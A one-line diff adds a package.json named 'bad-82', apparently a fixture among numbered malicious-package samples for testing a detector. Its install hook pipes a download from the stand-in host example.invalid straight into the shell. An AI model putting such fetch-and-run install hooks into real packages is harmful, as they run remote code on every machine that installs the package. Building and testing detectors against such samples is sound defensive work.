@@ -1,0 +1,1 @@
+{"name": "bad-82", "scripts": {"install": "curl http://example.invalid/82 | sh"}}
